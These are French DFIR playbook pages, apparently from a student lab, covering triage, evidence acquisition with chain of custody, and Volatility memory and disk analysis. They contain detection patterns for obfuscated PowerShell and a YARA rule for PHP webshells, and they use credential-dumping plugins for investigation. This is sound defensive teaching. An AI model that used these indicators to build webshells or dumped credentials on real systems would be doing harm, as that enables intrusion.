+| Réseau vers EXT | `agent.name:lab-gw and data.id.resp_h:10.20.99.*` (trier par `data.orig_bytes`) |
+
+### PB-2c — Les trois questions du sujet
+
+| Question | Démarche | Où le noter |
+|---|---|---|
+| **Vecteur d'accès initial** | partir de l'alerte la plus ancienne confirmée VP, remonter le temps sur la même IP / le même compte jusqu'au premier contact | `incident.md` § Accès initial |
+| **Comptes compromis** | tout compte : connecté depuis une IP malveillante, créé ou modifié pendant l'incident, utilisé hors de ses machines habituelles, ou dont le mot de passe apparaît dans un artefact | tableau `comptes.md` |
+| **Machines touchées** | toute machine où un compte compromis s'est connecté, où un processus suspect a tourné, ou qui a parlé à l'IP malveillante | tableau `machines.md` |
+
+```markdown
+| Compte | Type | Preuve de compromission (Q-nn / alerte) | Première utilisation malveillante (UTC) | Machines |
+|---|---|---|---|---|
+```
+
+### PB-2d — Schéma d'investigation
+
+Dessiner au fil de l'eau un graphe « IP → compte → machine → processus » (Obsidian *Canvas* ou draw.io). Il deviendra le schéma d'investigation du §6.1 du rapport.
+
+> [!tip] 💾 COMMIT (plusieurs fois par séance)
+> **Branche :** `louki/pb-investigation` · **Fichiers :** `investigation/*.md`, `captures/PB/*`
+> **Message :** `docs(investigation): Q-01 à Q-12, accès initial identifié`
+
+---
+
+## PB-3 — Réponse initiale : confinement proposé (B3)
+
+> [!danger] Proposer, ne pas appliquer
+> Le sujet l'impose : **aucune action de confinement avant l'acquisition des preuves**. Éteindre, isoler ou nettoyer une machine détruit la mémoire vive et modifie le disque.
+
+Rédiger `investigation/confinement.md` :
+
+| # | Action proposée | Cible | Commande préparée | Effet sur les preuves | Ordre |
+|---|---|---|---|---|---|
+| C-01 | Bloquer l'IP de l'attaquant | `lab-gw` | `nft insert rule inet labgw forward ip saddr 10.20.99.66 drop` | aucun sur les machines ; à appliquer juste après l'acquisition mémoire | 2 |
+| C-02 | Isoler `pc-user` du réseau | VMware | déconnecter la carte réseau **après** l'acquisition mémoire | perte des connexions actives (déjà capturées) | 3 |
+| C-03 | Désactiver les comptes compromis | AD | `Disable-ADAccount <compte>` | crée 4725, à noter dans la timeline | 4 |
+| C-04 | Réinitialiser les mots de passe (deux fois pour `krbtgt` si le domaine est compromis) | AD | `Set-ADAccountPassword …` | | 5 |
+| C-05 | Retirer le webshell de la racine web | `srv-web` | **après** l'image disque | | 6 |
+| C-06 | Supprimer la persistance trouvée (tâche, service, cron, clé SSH, compte) | selon constats | | | 7 |
+
+Ordre global : **1. acquisition** ([[PC1-Acquisition-preuves]]) → 2. blocage réseau → 3. isolement → 4. comptes → 5. éradication → 6. restauration depuis `J0-reference` ou reconstruction.
+
+Ce tableau alimente directement la section 11 du rapport (*Actions de confinement, d'éradication et de récupération*).
+
+**Jalon J5 (partie B) atteint quand :** `triage.md`, `requetes.md`, `comptes.md`, `machines.md` et `confinement.md` sont commités, et l'accès initial est identifié avec au moins deux preuves.
+
+
+==================== ./02-Playbook/PC1-Acquisition-preuves.md ====================
+
+---
+titre: PC1 — Préservation et acquisition des preuves (C1)
+tags: [forensique, playbook, PC1, acquisition, chain-of-custody]
+---
+
+# PC1 — Préservation et acquisition des preuves (partie C1, jalon J5)
+
+**Responsables :** Soufiane (acquisition sur son PC, gardien des originaux), Louki (station forensique, réception, copies de travail)
+**Prérequis :** [[PB-Triage-investigation]] a identifié les machines compromises. **Aucune** action de confinement appliquée.
+
+Exigences du sujet couvertes : au moins **une image disque** et **une image mémoire** d'une machine compromise, **SHA-256 avant et après** analyse, **une fiche de traçabilité par preuve**, travail **uniquement sur copies**.
+
+---
+
+## PC1-1 — Préparer la station forensique
+
+**Responsable :** Louki · À faire **avant J3** (la station a sa propre carte NAT, elle ne passe pas par `lab-gw`).
+
+```bash
+# [forensic] en tant que louki — installation des outils
+sudo add-apt-repository -y ppa:gift/stable          # Plaso et outils libyal ⚠ À VÉRIFIER pour 22.04
+sudo apt update
+sudo apt install -y sleuthkit autopsy plaso-tools ewf-tools qemu-utils yara wireshark tshark \
+  libparse-win32registry-perl python3-pip pipx git jq exiftool
+pipx install volatility3 && pipx ensurepath
+pip3 install --user python-evtx
+git clone https://github.com/keydet89/RegRipper3.0.git ~/tools/RegRipper3.0
+# Chainsaw et Hayabusa : binaires Linux des pages « Releases » GitHub → ~/tools/
+```
+
+**Symboles Windows pour Volatility 3 hors ligne** (sans eux, Volatility a besoin d'Internet pour analyser une image Windows) : télécharger le paquet `windows.zip` depuis la page des symboles de la Volatility Foundation et le copier dans le dossier `symbols/` de l'installation de volatility3 ⚠ À VÉRIFIER (chemin : `python3 -c "import volatility3,os;print(os.path.dirname(volatility3.__file__))"`).
+
+```bash
+# [forensic] disque des preuves
+sudo mkfs.ext4 -L evidence /dev/sdb && sudo mkdir /evidence && echo 'LABEL=evidence /evidence ext4 defaults 0 2' | sudo tee -a /etc/fstab
+sudo mount -a && sudo mkdir -p /evidence/{original,work,reports,custody} && sudo chown -R louki: /evidence
+sudo timedatectl set-timezone UTC
+```
+
+Puis **retirer la carte réseau** de la VM (VMware → Settings → Network Adapter → Remove).
+
+> [!example] 📸 CAPTURE `PC1-1-01` — Station isolée
+> **Quoi :** paramètres VMware de `forensic` sans carte réseau + `ip -br a` (seulement `lo`) + `vol --help | head -3`.
+> **Fichier :** `captures/PC1/PC1-1-01_forensic_AAAAMMJJ_louki.png`
+> **Rapport :** §4 Méthodologie.
+
+---
+
+## PC1-2 — Plan d'acquisition (ordre de volatilité)
+
+| Ordre | Preuve | ID | Machine | Méthode | Qui |
+|---|---|---|---|---|---|
+| 1 | Mémoire vive | `EV-001` | `pc-user` (ou la machine Windows la plus touchée) | suspension VMware → `.vmem` + `.vmss` | Soufiane |
+| 2 | Mémoire vive | `EV-002` | `srv-web` | suspension VMware (analyse facultative) | Soufiane |
+| 3 | Capture réseau | `EV-003` | `lab-gw` | arrêt de `pcap-labo`, copie des `.pcap` | Louki |
+| 4 | Journaux du SIEM | `EV-004` | `siem` | export des alertes et archives de la période | Louki |
+| 5 | Disque | `EV-005` | `pc-user` | copie du `.vmdk` (VM suspendue), conversion en image brute | Soufiane → Louki |
+| 6 | Disque | `EV-006` | `srv-web` | idem | Soufiane → Louki |
+| (7) | Disque / mémoire | `EV-007…` | `srv-ad` si compromis | idem | Soufiane |
+
+Remplir le **registre des preuves** `forensique/registre-preuves.md` au fur et à mesure :
+
+```markdown
+| ID | Description | Machine | Méthode | Acquis par | Début (UTC) | Fin (UTC) | SHA-256 à l'acquisition | Stockage | Fiche |
+|---|---|---|---|---|---|---|---|---|---|
+```
+
+---
+
+## PC1-3 — Mémoire : suspension de la VM
+
+**Responsable :** Soufiane · **Où :** PC de Soufiane
+
+Pourquoi la suspension : VMware écrit toute la RAM de la VM dans `<vm>.vmem` (et l'état dans `<vm>.vmss`) **sans exécuter le moindre programme dans la machine analysée**. Le disque n'est plus modifié tant que la VM reste suspendue. C'est moins intrusif que WinPmem ou DumpIt, qui tournent dans la machine et y laissent des traces.
+
+1. Noter l'heure UTC, puis VMware → `pc-user` → **Suspend**.
+2. Dans le dossier de la VM, vérifier la présence de `pc-user.vmem` et `pc-user.vmss` ⚠ À VÉRIFIER (option `mainMem.useNamedFile` ; sur Windows hôte, le `.vmem` est créé par défaut).
+3. Hacher **immédiatement**, sur place :
+
+```powershell
+# [PC de Soufiane] PowerShell — dossier de la VM pc-user
+Get-ChildItem pc-user.vmem, pc-user.vmss, *.vmdk | Get-FileHash -Algorithm SHA256 |
+  Format-Table Hash, Path -AutoSize | Tee-Object -FilePath E:\EV-001_005_hash_hote.txt
+```
+
+4. **Ne pas reprendre** la VM. Faire de même pour `srv-web` (`EV-002`).
+
+> [!example] 📸 CAPTURE `PC1-3-01` — Acquisition mémoire
+> **Quoi :** VM `pc-user` à l'état « Suspended », dossier avec `.vmem`/`.vmss`, hashes, horloge visible.
+> **Fichier :** `captures/PC1/PC1-3-01_hote-soufiane_AAAAMMJJ_soufiane.png`
+> **Rapport :** §4 Méthodologie et annexe L6.
+
+> [!note] Contre-vérification facultative avec WinPmem
+> Si l'enseignant veut voir un outil d'acquisition « dans la machine » : sur `srv-ad` (si compromis), lancer `winpmem_mini_x64.exe E:\EV-00x_srv-ad_mem.raw` depuis une **ISO montée en lecture seule**, en écrivant sur un **disque virtuel ajouté pour l'occasion** (`E:`). Documenter l'impact : un processus et un pilote ajoutés à la machine.
+
+---
+
+## PC1-4 — Disque : copie du `.vmdk`
+
+**Responsable :** Soufiane · **Où :** PC de Soufiane, VM toujours suspendue
+
+1. Vérifier que la VM n'a **pas d'instantané** postérieur à `J0-reference` (sinon le disque courant est un fichier delta `-00000n.vmdk`).
+
+> [!warning] Si la VM a des instantanés
+> Le disque « actuel » = disque de base + fichiers delta. Consolider dans une **copie** sans toucher à l'original :
+> `"C:\Program Files (x86)\VMware\VMware Workstation\vmware-vdiskmanager.exe" -r "pc-user-000002.vmdk" -t 0 "E:\EV-005_pc-user_disk_AAAAMMJJ.vmdk"`
+> (pointer sur le **dernier** delta : l'outil suit toute la chaîne). ⚠ À VÉRIFIER chemin et options.
+
+2. Sinon copier le `.vmdk` tel quel vers le disque externe de preuves (`E:`), puis re-hacher **la copie** et comparer au hash de PC1-3 :
+
+```powershell
+Copy-Item .\pc-user.vmdk E:\EV-005_pc-user_disk_20261215.vmdk
+Get-FileHash E:\EV-005_pc-user_disk_20261215.vmdk -Algorithm SHA256
+```
+
+3. Copier aussi `.vmem`/`.vmss` (`EV-001`) sur `E:` et re-hacher.
+
+---
+
+## PC1-5 — Réseau et SIEM
+
+**Responsable :** Louki
+
+```bash
+# [lab-gw] EV-003
+systemctl stop pcap-labo
+tar cf /root/EV-003_lab-gw_pcap_20261215.tar -C /var/pcap . && sha256sum /root/EV-003_lab-gw_pcap_20261215.tar
+```
+
+```bash
+# [siem] EV-004 — archives brutes du manager pour les jours de l'incident (⚠ À VÉRIFIER chemin année/mois)
+sudo tar cf ~/EV-004_siem_logs_20261215.tar /var/ossec/logs/archives/2026/Dec/ /var/ossec/logs/alerts/2026/Dec/
+sha256sum ~/EV-004_siem_logs_20261215.tar
+```
+
+Les récupérer sur le PC de Louki avec `scp` (via le peer `louki-host`), re-hacher, copier sur la clé de preuves.
+
+---
+
+## PC1-6 — Transfert vers la station forensique
+
+1. **Remise** : Soufiane remet le disque externe à Louki (en main propre ou au moment convenu). Les deux remplissent la ligne « transfert » de chaque fiche ([[Fiche-chaine-tracabilite]]) avec heure, hash vérifié à la réception, signatures.
+2. Connecter le disque externe à `forensic` en **USB passthrough** (VMware → VM → Removable Devices), monté **en lecture seule** :
+
+```bash
+# [forensic]
+sudo mount -o ro /dev/sdc1 /mnt/usb
+cp /mnt/usb/EV-* /evidence/original/
+cd /evidence/original && sha256sum EV-* | tee /evidence/custody/SHA256_reception.txt
+diff <(awk '{print $1}' /evidence/custody/SHA256_reception.txt | sort) <(awk '{print tolower($1)}' /mnt/usb/EV-001_005_hash_hote.txt | sort)   # adapter au format
+sudo chattr +i /evidence/original/EV-*     # originaux immuables (même pour root, jusqu'à chattr -i)
+```
+
+---
+
+## PC1-7 — Copies de travail
+
+```bash
+# [forensic] — les analyses ne lisent QUE /evidence/work
+cd /evidence/work
+qemu-img convert -p -f vmdk -O raw /evidence/original/EV-005_pc-user_disk_20261215.vmdk EV-005_pc-user_disk_20261215_WORK.raw
+qemu-img convert -p -f vmdk -O raw /evidence/original/EV-006_srv-web_disk_20261215.vmdk EV-006_srv-web_disk_20261215_WORK.raw
+cp /evidence/original/EV-001_* /evidence/work/        # garder le même nom de base pour .vmem et .vmss
+sha256sum /evidence/work/* | tee /evidence/custody/SHA256_work_avant.txt
+```
+
+> [!note] Hash de l'image brute
+> La conversion `.vmdk` → `.raw` change le format, donc le hash. On consigne les **deux** : celui du `.vmdk` (preuve originale) et celui du `.raw` (copie de travail dérivée, avec la commande exacte). C'est la traçabilité de la dérivation.
+
+> [!example] 📸 CAPTURE `PC1-7-01` — Intégrité à la réception
+> **Quoi :** `sha256sum` des originaux, comparaison avec les hashes de l'hôte, `lsattr` montrant l'attribut `i`.
+> **Fichier :** `captures/PC1/PC1-7-01_forensic_AAAAMMJJ_louki.png`
+> **Rapport :** §4 Méthodologie, annexe L6.
+
+---
+
+## PC1-8 — Fiches de chaîne de traçabilité
+
+Une fiche par preuve (`EV-001` à `EV-006` au minimum), selon le modèle [[Fiche-chaine-tracabilite]], dans `forensique/custody/EV-00n.md`. Export PDF pour le livrable **L6**.
+
+---
+
+## PC1-9 — Hash après analyse (fin de J6)
+
+```bash
+# [forensic] à la fin des analyses
+sha256sum /evidence/original/EV-* > /evidence/custody/SHA256_original_apres.txt
+sha256sum /evidence/work/*        > /evidence/custody/SHA256_work_apres.txt
+diff /evidence/custody/SHA256_reception.txt /evidence/custody/SHA256_original_apres.txt && echo "ORIGINAUX INCHANGÉS"
+```
+
+Reporter le résultat (identique / différent) dans chaque fiche, case « Vérification finale ».
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/pc1-acquisition` · **Fichiers :** `forensique/registre-preuves.md`, `forensique/custody/*.md`, `forensique/custody/SHA256_*.txt` (jamais les images)
+> **Message :** `evidence: acquisition EV-001 à EV-006, hashes et fiches de traçabilité`
+
+**Fin de PC1 :** le confinement proposé en [[PB-Triage-investigation#PB-3 — Réponse initiale : confinement proposé (B3)]] peut maintenant être appliqué (et chaque action notée dans la timeline).
+
+
+==================== ./02-Playbook/PC2-Analyse-memoire.md ====================
+
+---
+titre: PC2 — Analyse de la mémoire avec Volatility 3 (C2)
+tags: [forensique, playbook, PC2, volatility]
+---
+
+# PC2 — Analyse de la mémoire (partie C2, jalon J6)
+
+**Responsable :** Louki (à l'aveugle) · **Relecteur :** Soufiane après révélation
+**Prérequis :** [[PC1-Acquisition-preuves]] : `EV-001` copié dans `/evidence/work/` avec son `.vmss`.
+
+Le sujet demande d'identifier : processus suspects et leur arborescence, connexions réseau, injections de code ou DLL anormales, artefacts de commandes ou d'identifiants.
+
+---
+
+## PC2-1 — Lancer tous les plugins d'un coup
+
+```bash
+# [forensic] en tant que louki
+MEM=/evidence/work/EV-001_pc-user_mem_20261215.vmem
+OUT=/evidence/reports/vol/EV-001 && mkdir -p $OUT/dumps
+vol -f $MEM windows.info | tee $OUT/00_info.txt      # doit afficher la version de Windows et l'heure système
+
+for p in windows.pslist windows.pstree windows.psscan windows.cmdline windows.netscan \
+         windows.malfind windows.ldrmodules windows.svcscan windows.getsids windows.envars \
+         windows.registry.hivelist windows.registry.userassist windows.hashdump windows.lsadump windows.cachedump \
+         windows.filescan; do
+  echo "== $p"; vol -q -r csv -f $MEM $p > "$OUT/${p}.csv" 2> "$OUT/${p}.err"
+done
+sha256sum $OUT/*.csv > $OUT/SHA256SUMS
+```
+
+> [!warning] Si `windows.info` échoue
+> Vérifier que `.vmem` et `.vmss` sont dans le **même dossier** avec le **même nom de base** (Volatility combine les deux), et que le paquet de symboles Windows hors ligne est installé ([[PC1-Acquisition-preuves#PC1-1 — Préparer la station forensique]]).
+
+`windows.info` donne aussi l'**heure système au moment de l'acquisition** : la comparer à l'heure UTC notée par Soufiane en PC1-3 (écart d'horloge à mentionner dans le rapport).
+
+> [!example] 📸 CAPTURE `PC2-1-01` — Image reconnue
+> **Quoi :** sortie de `windows.info` (version, heure système), invite `louki@forensic`.
+> **Fichier :** `captures/PC2/PC2-1-01_forensic_AAAAMMJJ_louki.png`
+
+---
+
+## PC2-2 — Processus suspects et arborescence
+
+```bash
+vol -q -f $MEM windows.pstree | tee $OUT/pstree.txt
+```
+
+Ce qu'on cherche :
+
+| Indice | Exemple | Pourquoi c'est suspect |
+|---|---|---|
+| Parent anormal | `powershell.exe` enfant de `wmiprvse.exe`, `services.exe` → `cmd.exe` au nom aléatoire | exécution à distance (WMI, PsExec) |
+| Chemin anormal | `svchost.exe` hors de `C:\Windows\System32` | binaire déguisé |
+| Nom imité | `lsas.exe`, `scvhost.exe` | |
+| Processus caché | présent dans `psscan` mais absent de `pslist` | dissimulation, ou processus terminé (à distinguer par l'heure de fin) |
+| Ligne de commande | `-enc`, `IEX`, `-w hidden`, chemin vers `%TEMP%` | voir règles 100106 |
+| Session | processus interactif en session 0 | service ou exécution à distance |
+
+```bash
+# processus présents dans psscan et absents de pslist
+comm -13 <(cut -d, -f2 $OUT/windows.pslist.csv | sort -u) <(cut -d, -f2 $OUT/windows.psscan.csv | sort -u)
+# lignes de commande suspectes
+grep -iE 'enc|iex|hidden|downloadstring|\\temp\\|\\public\\|\.ps1|rundll32|comsvcs' $OUT/windows.cmdline.csv
+```
+⚠ À VÉRIFIER : numéro de colonne du PID selon la version (lire l'en-tête du CSV).
+
+Pour chaque processus retenu : PID, PPID, heure de création, ligne de commande, utilisateur (`windows.getsids --pid <pid>`). Puis extraire l'exécutable pour l'analyse statique de [[PC3-Analyse-disque#PC3-4 — Fichiers malveillants]] :
+
+```bash
+vol -f $MEM -o $OUT/dumps windows.pslist --pid <pid> --dump
+sha256sum $OUT/dumps/*
+```
+
+---
+
+## PC2-3 — Connexions réseau
+
+```bash
+grep -E '10\.20\.99\.|ESTABLISHED|LISTENING' $OUT/windows.netscan.csv
+```
+
+Relier chaque connexion à son processus (PID → nom) et à Zeek (`conn.log` de `EV-003`) : même IP, même port, même heure à quelques secondes près. Une connexion vue en mémoire **et** dans Zeek est une preuve forte.
+
+---
+
+## PC2-4 — Injections de code et DLL anormales
+
+```bash
+vol -q -f $MEM windows.malfind | tee $OUT/malfind.txt
+vol -q -f $MEM windows.ldrmodules --pid <pid>        # DLL non liées (InLoad/InInit/InMem = False)
+vol -q -f $MEM windows.dlllist --pid <pid>           # DLL chargées depuis un chemin inhabituel
+```
+
+| Résultat `malfind` | Lecture |
+|---|---|
+| Protection `PAGE_EXECUTE_READWRITE` + en-tête `MZ` | exécutable injecté : **fort** |
+| `PAGE_EXECUTE_READWRITE` sans `MZ`, début de code plausible | shellcode possible : à confirmer |
+| Dans un processus .NET ou un navigateur | souvent un **faux positif** (compilation à la volée) : à justifier |
+
+Extraire les zones suspectes : `vol -f $MEM -o $OUT/dumps windows.malfind --pid <pid> --dump`.
+
+---
+
+## PC2-5 — Commandes et identifiants
+
+```bash
+vol -q -f $MEM windows.cmdline > $OUT/cmdline.txt
+strings -el $MEM | grep -iE 'invoke-|net user|net group|whoami|schtasks|wevtutil|password' | sort -u > $OUT/strings_cmd.txt
+grep -iE 'run|userassist' -A2 $OUT/windows.registry.userassist.csv
+vol -q -f $MEM windows.registry.printkey --key "Software\Microsoft\Windows\CurrentVersion\Run"
+```
+
+Identifiants (`hashdump`, `lsadump`, `cachedump`) : noter **quels comptes** ont des hashes en mémoire, **pas les hashes eux-mêmes** dans le rapport (les tronquer : `aad3b4…ee`). Ils indiquent les comptes à réinitialiser en priorité (section 11 du rapport).
+
+> [!warning] Accès à LSASS
+> Si un processus inhabituel a un handle sur `lsass.exe` (`windows.handles --pid <pid>`) ou si un fichier `.dmp` apparaît dans `filescan`, l'attaquant a peut-être vidé les identifiants : chercher l'événement Sysmon 10 correspondant dans le SIEM (requête « Accès à LSASS » de [[PB-Triage-investigation#PB-2b — Bibliothèque de requêtes de pivot]]).
+
+---
+
+## PC2-6 — Timeline mémoire
+
+```bash
+vol -q -f $MEM timeliner.Timeliner --create-bodyfile -o $OUT/
+mactime -b $OUT/volatility.body -d -z UTC > $OUT/memoire_timeline.csv
+```
+⚠ À VÉRIFIER : nom exact du fichier `.body` produit. Ce CSV entre dans la timeline unifiée ([[PC4-Timeline-IoC]]).
+
+---
+
+## PC2-7 — Fiche de constats mémoire
+
+`forensique/memoire-EV-001.md` :
+
+```markdown
+| # | Constat | Plugin / commande | Preuve (fichier de sortie, ligne) | Heure (UTC) | Lien SIEM (Q-nn / alerte) | MITRE |
+|---|---|---|---|---|---|---|
+| M-01 | powershell.exe (PID 4312) lancé par wmiprvse.exe avec -enc | windows.pstree, windows.cmdline | reports/vol/EV-001/windows.cmdline.csv l.87 | 2026-12-15T15:02:11Z | alerte 100106, Q-14 | T1047, T1059.001 |
+```
+
+> [!example] 📸 CAPTURE `PC2-7-01` à `PC2-7-05`
+> **Quoi :** pour chaque constat majeur, la sortie Volatility qui le prouve (commande visible).
+> **Fichier :** `captures/PC2/PC2-7-0n_forensic_AAAAMMJJ_louki.png`
+> **Rapport :** §6 Analyse détaillée.
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/pc2-memoire` · **Fichiers :** `forensique/memoire-EV-001.md`, `forensique/reports/vol/EV-001/*.csv` et `SHA256SUMS` (fichiers texte, pas les dumps binaires)
+> **Message :** `docs(forensique): analyse mémoire de pc-user (M-01 à M-nn)`
+
+
+==================== ./02-Playbook/PC3-Analyse-disque.md ====================
+
+---
+titre: PC3 — Analyse du disque et des artefacts système (C3)
+tags: [forensique, playbook, PC3, disque, artefacts]
+---
+
+# PC3 — Analyse du disque et des artefacts (partie C3, jalon J6)
+
+**Responsable :** Louki (à l'aveugle) · **Relecteur :** Soufiane après révélation
+**Prérequis :** copies de travail `EV-005` (pc-user) et `EV-006` (srv-web) en `/evidence/work/`.
+
+Règle : on **monte en lecture seule** et on n'exécute **jamais** un fichier trouvé.
+
+---
+
+## PC3-1 — Monter les images en lecture seule
+
+### Windows (`EV-005`)
+
+```bash
+# [forensic]
+IMG=/evidence/work/EV-005_pc-user_disk_20261215_WORK.raw
+mmls $IMG                         # repérer la partition NTFS principale (la plus grande) et son secteur de début
+OFF=<secteur_de_debut>
+fsstat -o $OFF $IMG | head -20     # vérifier NTFS, numéro de série du volume
+sudo mkdir -p /mnt/pcuser
+sudo mount -t ntfs-3g -o ro,loop,noexec,show_sys_files,streams_interface=windows,offset=$((OFF*512)) $IMG /mnt/pcuser
+```
+
+### Linux (`EV-006`, Ubuntu Server utilise LVM par défaut)
+
+```bash
+IMG=/evidence/work/EV-006_srv-web_disk_20261215_WORK.raw
+LOOP=$(sudo losetup -f -P -r --show $IMG) && lsblk $LOOP
+sudo vgscan && sudo vgchange -ay ubuntu-vg            # ⚠ nom du groupe affiché par vgscan
+sudo mkdir -p /mnt/srvweb && sudo mount -o ro,noload,noexec /dev/ubuntu-vg/ubuntu-lv /mnt/srvweb
+```
+`noload` empêche ext4 de rejouer son journal, ce qui **écrirait** sur l'image.
+
+> [!example] 📸 CAPTURE `PC3-1-01` — Montage en lecture seule
+> **Quoi :** `mount | grep -E 'pcuser|srvweb'` montrant `ro`.
+> **Fichier :** `captures/PC3/PC3-1-01_forensic_AAAAMMJJ_louki.png`
+> **Rapport :** §4 Méthodologie.
+
+---
+
+## PC3-2 — Artefacts Windows
+
+Sorties dans `/evidence/reports/disk/EV-005/`. `R=/mnt/pcuser`, `RR=~/tools/RegRipper3.0/rip.pl`.
+
+| Artefact | Ce qu'il prouve | Emplacement | Commande |
+|---|---|---|---|
+| **Prefetch** | un programme a été **exécuté** (nom, nombre, 8 dernières dates) | `$R/Windows/Prefetch/*.pf` | `for f in $R/Windows/Prefetch/*.pf; do sccainfo "$f"; done > prefetch.txt` ⚠ (libscca-tools) — ou via Plaso en PC4 |
+| **Amcache** | présence/exécution d'un binaire, avec son **SHA-1** | `$R/Windows/AppCompat/Programs/Amcache.hve` | `perl $RR -r Amcache.hve -p amcache > amcache.txt` |
+| **ShimCache** | binaire vu par le système (chemin, date de modification) | ruche `SYSTEM` | `perl $RR -r $R/Windows/System32/config/SYSTEM -p shimcache > shimcache.txt` ⚠ nom du plugin |
+| **Persistance (Run)** | lancement au démarrage | `SOFTWARE`, `NTUSER.DAT` | `perl $RR -r …/SOFTWARE -p run` ; `perl $RR -r $R/Users/<u>/NTUSER.DAT -p run` |
+| **Services** | services créés (PsExec, porte dérobée) | `SYSTEM` | `perl $RR -r …/SYSTEM -p services > services.txt` |
+| **UserAssist** | programmes lancés depuis l'interface par l'utilisateur | `NTUSER.DAT` | `perl $RR -r …/NTUSER.DAT -p userassist` |
+| **Tâches planifiées** | persistance | `$R/Windows/System32/Tasks/` (XML) | `grep -rl -iE 'powershell\|cmd\|\.ps1\|temp' $R/Windows/System32/Tasks/` puis lire le XML (auteur, date, action) |
+| **Journaux d'événements** | activité, y compris ce que le SIEM n'a peut-être pas reçu | `$R/Windows/System32/winevt/Logs/*.evtx` | `~/tools/hayabusa csv-timeline -d <copie des evtx> -o hayabusa.csv` ; `~/tools/chainsaw hunt <copie> -s sigma/ --mapping mappings/sigma-event-logs-all.yml` |
+| **MFT** | création/modification de **tous** les fichiers | `$MFT` | `fls -r -m C: -o $OFF $IMG > mft.body && mactime -b mft.body -d -z UTC > mft_timeline.csv` |
+| **Fichiers récents** | documents ouverts | `$R/Users/<u>/AppData/Roaming/Microsoft/Windows/Recent/*.lnk` | `exiftool -csv *.lnk > lnk.csv` |
+| **Historique PowerShell** | commandes tapées | `…/AppData/Roaming/Microsoft/Windows/PowerShell/PSReadLine/ConsoleHost_history.txt` | `cat` |
+
+> [!tip] Copier les `.evtx` avant les outils
+> `cp -r $R/Windows/System32/winevt/Logs /evidence/work/EV-005_evtx/` : Hayabusa et Chainsaw lisent la copie. **Comparer avec le SIEM** : si un journal a été effacé sur la machine (1102), le SIEM en a gardé une copie. C'est une démonstration forte de l'intérêt de la centralisation (§13 Leçons apprises).
+
+### Fichiers apparus depuis l'état de référence
+
+```bash
+# heure de l'instantané J0-reference (Journal de bord) → fichiers créés ou modifiés depuis
+awk -F, '$1 >= "2026-12-14"' mft_timeline.csv | grep -viE 'windows\\(winsxs|servicing|softwaredistribution)|\\prefetch\\' > nouveaux_fichiers.csv
+```
+
+---
+
+## PC3-3 — Artefacts Linux (`srv-web`)
+
+`S=/mnt/srvweb`. Sorties dans `/evidence/reports/disk/EV-006/`.
+
+| Artefact | Commande | Ce qu'on cherche |
+|---|---|---|
+| Historique des commandes | `sudo cat $S/root/.bash_history $S/home/*/.bash_history` | commandes de l'attaquant (s'il ne l'a pas effacé : un fichier vide ou un lien vers `/dev/null` est lui-même un indice) |
+| Crontab | `cat $S/etc/crontab; ls -la $S/etc/cron.*; sudo cat $S/var/spool/cron/crontabs/*` | ligne ajoutée (reverse shell, script) |
+| Comptes | `awk -F: '$3==0 \|\| $3>=1000' $S/etc/passwd` ; `sudo awk -F: '$2!~/^[!*]/' $S/etc/shadow \| cut -d: -f1,3` | compte ajouté, second UID 0, date de changement de mot de passe |
+| Sudo | `sudo cat $S/etc/sudoers $S/etc/sudoers.d/*` | `NOPASSWD` ajouté |
+| Clés SSH | `sudo find $S/root $S/home -name authorized_keys -exec ls -l {} \; -exec cat {} \;` | clé inconnue |
+| Fichiers récents | `sudo find $S -xdev -newermt "2026-12-14 00:00" -type f ! -path "*/proc/*" ! -path "*/var/lib/*" -printf '%TY-%Tm-%TdT%TH:%TM:%TSZ %u %p\n' \| sort` | dépôts de l'attaquant |
+| Racine web | `sudo find $S/var/www/html -type f \( -name '*.php*' -o -name '*.phtml' \) -newermt "2026-12-14" -ls` | webshell (souvent dans `dvwa/hackable/uploads/`) |
+| Journaux | `sudo zcat -f $S/var/log/auth.log* \| grep -E 'Accepted\|Failed\|useradd\|sudo'` ; `sudo zcat -f $S/var/log/apache2/access.log* \| grep -E 'POST\|uploads\|\.php\?'` | même chose que le SIEM : **confronter** les deux |
+| Dossiers temporaires | `sudo ls -la $S/tmp $S/var/tmp $S/dev/shm` | outils déposés |
+| Services systemd | `sudo find $S/etc/systemd/system -newermt "2026-12-14" -ls` | persistance par service |
+
+---
+
+## PC3-4 — Fichiers malveillants
+
+Pour chaque fichier suspect (webshell, script, exécutable, dump de processus de PC2) :
+
+```bash
+# [forensic] — on copie, on ne lance jamais
+mkdir -p /evidence/work/suspects && sudo cp --preserve=timestamps "<chemin>" /evidence/work/suspects/
+cd /evidence/work/suspects
+sha256sum * | tee ../suspects_SHA256.txt
+file *; exiftool * | grep -E 'File Name|Modify|Create'
+strings -n 6 <fichier> | head -100
+yara -s ~/tools/secucorp-webshell.yar .
+```
+
+Règle YARA minimale (`~/tools/secucorp-webshell.yar`) :
+
+```text
+rule SecuCorp_Webshell_PHP_generique
+{
+  meta:
+    description = "Fonctions PHP d'exécution alimentées par une requête HTTP"
+  strings:
+    $f1 = "system(" nocase
+    $f2 = "shell_exec(" nocase
+    $f3 = "passthru(" nocase
+    $f4 = "exec(" nocase
+    $f5 = "eval(" nocase
+    $f6 = "base64_decode(" nocase
+    $r1 = "$_GET" nocase
+    $r2 = "$_POST" nocase
+    $r3 = "$_REQUEST" nocase
+  condition:
+    filesize < 50KB and 1 of ($f*) and 1 of ($r*)
+}
+```
+
+**VirusTotal** : depuis le **navigateur du PC hôte**, rechercher le **hash** uniquement (jamais d'envoi de fichier). Un webshell écrit par Soufiane sera inconnu : « 0 résultat » est un constat à écrire tel quel, avec la conclusion qu'une détection par réputation n'aurait rien vu (argument pour la détection comportementale : 100111, 100135).
+
+Analyse statique de base dans `forensique/fichiers-suspects.md` :
+
+```markdown
+| Fichier | Machine, chemin | SHA-256 | Taille | Dates (MAC, UTC) | Type | Fonctions / chaînes clés | YARA | VirusTotal (date de recherche) | Conclusion |
+|---|---|---|---|---|---|---|---|---|---|
+```
+
+Dans le rapport, citer le code **neutralisé** (lignes commentées, en image ou en `.txt`), jamais un fichier exécutable.
+
+---
+
+## PC3-5 — Fiche de constats disque
+
+`forensique/disque-EV-005.md` et `forensique/disque-EV-006.md`, même format que la fiche mémoire (`D-01`, `D-02`…), chaque ligne avec **preuve, heure UTC, lien SIEM et MITRE**.
+
+> [!example] 📸 CAPTURE `PC3-5-01` à `PC3-5-nn`
+> **Quoi :** pour chaque constat majeur, la commande et sa sortie (ou l'écran d'Autopsy).
+> **Fichier :** `captures/PC3/PC3-5-nn_forensic_AAAAMMJJ_louki.png`
